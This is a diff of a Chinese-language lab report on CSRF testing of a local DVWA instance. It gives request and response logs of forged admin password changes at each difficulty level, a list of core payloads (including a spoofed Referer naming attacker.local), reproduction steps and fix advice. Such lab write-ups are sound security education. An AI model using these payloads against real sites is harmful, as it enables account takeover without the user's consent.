 - 证明请求/响应: `{"params": {"password_new": "dvwa_csrf_tmp_high_20260602", "password_conf": "dvwa_csrf_tmp_high_20260602", "Change": "Change", "user_token": "ec5b6c59d95bb316e4d12c5b580bb266"}, "markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "password_changed": true, "request_file": {"difficulty": "high", "label": "token-aware-password-change", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=dvwa_csrf_tmp_high_20260602&password_conf=dvwa_csrf_tmp_high_20260602&Change=Change&user_token=ec5b6c59d95bb316e4d12c5b580bb266", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_new": "dvwa_csrf_tmp_high_20260602", "password_conf": "dvwa_csrf_tmp_high_20260602", "Change": "Change", "user_token": "ec5b6c59d95bb316e4d12c5b580bb266"}, "data": null, "json": null, "response_length": 6067, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.046}}`
 - 恢复验证: `{"response_markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "restored": true, "request_file": {"difficulty": "high", "label": "restore-password", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=password&password_conf=password&Change=Change&user_token=86a2e12236aa714707b205c1d168da13", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_new": "password", "password_conf": "password", "Change": "Change", "user_token": "86a2e12236aa714707b205c1d168da13"}, "data": null, "json": null, "response_length": 6067, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.047}}`
+
 ### impossible
+
 - 表单字段: `['password_current', 'password_new', 'password_conf', 'Change', 'user_token']`; token_present=`True`
 - 基线证据: `{"missing_token_markers": [], "wrong_current_markers": ["Passwords did not match or current password incorrect."]}`
 - 证明请求/响应: `{"legitimate_params": {"password_current": "password", "password_new": "dvwa_csrf_tmp_impossible_20260602", "password_conf": "dvwa_csrf_tmp_impossible_20260602", "Change": "Change", "user_token": "b6d5d66b2f26e790e0647e24573b6e21"}, "markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "password_changed_when_current_password_known": true, "request_file": {"difficulty": "impossible", "label": "legitimate-change-with-current-password", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_current=password&password_new=dvwa_csrf_tmp_impossible_20260602&password_conf=dvwa_csrf_tmp_impossible_20260602&Change=Change&user_token=b6d5d66b2f26e790e0647e24573b6e21", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_current": "password", "password_new": "dvwa_csrf_tmp_impossible_20260602", "password_conf": "dvwa_csrf_tmp_impossible_20260602", "Change": "Change", "user_token": "b6d5d66b2f26e790e0647e24573b6e21"}, "data": null, "json": null, "response_length": 6190, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials Current password: New password: Confirm new password: Password Changed. Note: Browsers", "duration_s": 0.048}}`
 - 恢复验证: `{"response_markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "restored": true, "request_file": {"difficulty": "impossible", "label": "restore-password", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_current=dvwa_csrf_tmp_impossible_20260602&password_new=password&password_conf=password&Change=Change&user_token=3890586ae023c8681a6ce6b59454fe86", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_current": "dvwa_csrf_tmp_impossible_20260602", "password_new": "password", "password_conf": "password", "Change": "Change", "user_token": "3890586ae023c8681a6ce6b59454fe86"}, "data": null, "json": null, "response_length": 6190, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials Current password: New password: Confirm new password: Password Changed. Note: Browsers", "duration_s": 0.05}}`
 
 ## 截图
+
 Playwright 截图成功，命令: `node .\generated-harnesses\csrf_playwright_screenshots.js .\screenshots`。
+
 - `screenshots/high/baseline-missing-token.png`
 
   ![](file:///D:/WorkSpace/%E7%BB%BC%E5%90%88%E5%AE%9E%E8%B7%B55/dvwa-skills/experiment-artifacts/dvwa-results/csrf-progression-20260602-103818/screenshots/high/baseline-missing-token.png)
@@ -1978,6 +1999,7 @@ Playwright 截图成功，命令: `node .\generated-harnesses\csrf_playwright_sc
   ![](file:///D:/WorkSpace/%E7%BB%BC%E5%90%88%E5%AE%9E%E8%B7%B55/dvwa-skills/experiment-artifacts/dvwa-results/csrf-progression-20260602-103818/screenshots/medium/verify-temp-password.png)
 
 ## 计时汇总
+
 - 开始: `2026-06-02T10:44:52+08:00`
 - 结束: `2026-06-02T10:50:44+08:00`
 - 总耗时: 约 `4.321`s（HTTP harness）；截图为后续补充执行。
@@ -1985,18 +2007,21 @@ Playwright 截图成功，命令: `node .\generated-harnesses\csrf_playwright_sc
 - 分难度耗时: low=0.301s, medium=0.416s, high=0.545s, impossible=0.499s
 
 ## 结果
+
 - low: `vulnerable`，无 CSRF 防护，密码变更和恢复均成功。
 - medium: `vulnerable`，Referer 子串校验可绕过。
 - high: `conditionally_exploitable_same_origin_token_required`，缺失/错误 token 失败；fresh token 成功，但这不等同于外部站点可盲打 CSRF。
 - impossible: `not_vulnerable`，fresh token + `password_current` 校验阻止 CSRF。
 
 ## 修复建议
+
 - 所有状态变更请求使用服务端绑定的 CSRF token，并验证 token 时效和会话所属。
 - 不要依赖 Referer 子串；如作辅助控制，需要解析 Origin/Referer 并做严格白名单匹配。
 - 密码变更要求当前密码或重新认证。
 - Cookie 设置 `HttpOnly`, `Secure`, `SameSite=Lax/Strict`。
 
 ## 复现步骤
+
 1. 登录 `http://127.0.0.1/dvwa/login.php`，账号 `admin/password`。
 2. 在 `security.php` 依次设置 `low`, `medium`, `high`, `impossible`。
 3. 每级访问 `vulnerabilities/csrf/` 记录表单字段和 token。
@@ -2007,6 +2032,7 @@ Playwright 截图成功，命令: `node .\generated-harnesses\csrf_playwright_sc
 8. 每级结束用 `test_credentials.php` 验证临时密码和恢复后的 `password`。
 
 ## 产物
+
 - Markdown 报告: `report.md`
 - JSON 报告: `report.json`
 - 操作日志: `operation-log.jsonl`
@@ -2018,27 +2044,33 @@ Playwright 截图成功，命令: `node .\generated-harnesses\csrf_playwright_sc
 ## 实验总报告可提取信息
 
 ### 实验结论
+
 low/medium 可利用；high 阻止盲跨站 CSRF 但存在同源 token 条件路径；impossible 因 fresh token 和当前密码校验无独立 CSRF 解。
 
 ### 各难度漏洞成因
+
 - low: 无 token/Referer/current-password 校验。
 - medium: `HTTP_REFERER` 只做 `SERVER_NAME` 子串检查。
 - high: fresh `user_token` 阻止盲 CSRF；服务端未要求当前密码。
 - impossible: 同时要求 fresh `user_token` 和 `password_current`。
 
 ### 解题步骤
+
 登录 -> 切换难度 -> 检查页面表单 -> 阅读对应源码 -> 基线失败探测 -> 提交临时密码 payload -> `test_credentials.php` 验证 -> 恢复 `password`。
 
 ### 使用工具与操作
+
 `PowerShell`, `Python 3.11 requests`, `Node Playwright`, `npm.cmd install playwright@1.60.0 --no-audit --no-fund`。
 
 ### 核心 payload/测试输入
+
 - low: `password_new=dvwa_csrf_tmp_low_20260602&password_conf=dvwa_csrf_tmp_low_20260602&Change=Change`
 - medium: `Referer: http://127.0.0.1.attacker.local/csrf.html`
 - high: `password_new=dvwa_csrf_tmp_high_20260602&password_conf=dvwa_csrf_tmp_high_20260602&Change=Change&user_token=<fresh token>`
 - impossible: `password_current=wrong-current-password&password_new=dvwa_csrf_tmp_impossible_20260602&password_conf=dvwa_csrf_tmp_impossible_20260602&Change=Change&user_token=<fresh token>`
 
 ### 关键截图
+
 - `screenshots/high/baseline-missing-token.png`
 - `screenshots/high/module-page.png`
 - `screenshots/high/security-set.png`
@@ -2054,29 +2086,34 @@ low/medium 可利用；high 阻止盲跨站 CSRF 但存在同源 token 条件路
 - ... total 22 screenshots, see `screenshots/screenshots.json`
 
 ### 复现步骤总结
+
 在授权本地 DVWA 中使用已登录会话按 low/medium/high/impossible 顺序复现，并在每次状态变更后恢复 `admin/password`。
 
 ### impossible/无解原因
+
 `impossible.php` 先校验 `user_token`，再查询当前用户的 `password_current` 哈希；不知道当前密码时无法构造 CSRF 变更请求。
 
 ### 辅助脚本
+
 - `generated-harnesses/csrf_progression_harness.py`
 - `generated-harnesses/csrf_playwright_screenshots.js`
 - `generated-harnesses/fix_report.py`
 
 ### 起止时间和耗时
+
 - 开始: `2026-06-02T10:44:52+08:00`
 - 结束: `2026-06-02T10:50:44+08:00`
 - 耗时: HTTP harness `4.321`s，截图为后续补充。
 
 ### 人工验证关注点
+
 检查 `security` cookie 和当前难度一致；检查请求证据中的成功/失败标记；检查最终 `admin/password` 能登录。
 
 ## 局限
+
 - 未使用 Burp/ZAP 代理历史；请求证据由 `requests/*.json` 保存。
 - `py -3` 指向 Python 3.14.0a5，导入 `requests` 时出现 Windows access violation；实际使用 `py -3.11` 执行。
 - high 的 fresh-token 成功是同源/授权 harness 证据，不表示外部站点可盲打 CSRF。
-
 
 <div class="page-break"></div>
 
@@ -2615,7 +2652,6 @@ dvwa-results/file-inclusion-progression-20260608-143425/generated-harnesses/file
 - 成功标记以 `User-agent: *` 和 `Disallow: /` 为准，不以 HTTP `200` 单独判断。
 - 不要把 payload 指向系统敏感文件或外部 URL；本实验仅使用 DVWA 本地只读文件。
 
-
 <div class="page-break"></div>
 
 # 第六部分 File Upload 单题输出报告
@@ -3064,7 +3100,6 @@ Playwright 自动截图已捕获登录态、安全等级页、模块页和 proof
 - 本次 payload 只做 echo-only marker，不做命令执行或持久化，因此报告不覆盖上传后进一步利用链。
 - PowerShell 控制台可能对二进制 JPEG 预览出现乱码；报告采用 ASCII marker、JSON 布尔值和源码行号作为判定依据。
 
-
 <div class="page-break"></div>
 
 # 第七部分 OWASP Juice Shop 授权主动渗透测试输出报告
@@ -3444,9 +3479,7 @@ ZAP 告警作为扫描线索；下方“已验证发现”以源码、requests�
 3. 为 DOM XSS、RESTful XSS、存储型 XSS 分别补浏览器上下文和 CSP bypass 验证。
 4. 根据 `server.ts` 中所有 `vuln-code-snippet` 路径扩展专项报告，但每次仍应保留请求模型、证据和清理记录。
 
-
 <div class="page-break"></div>
-
 
 # 第八部分 综合分析：AI 在网络安全中的应用研究
 
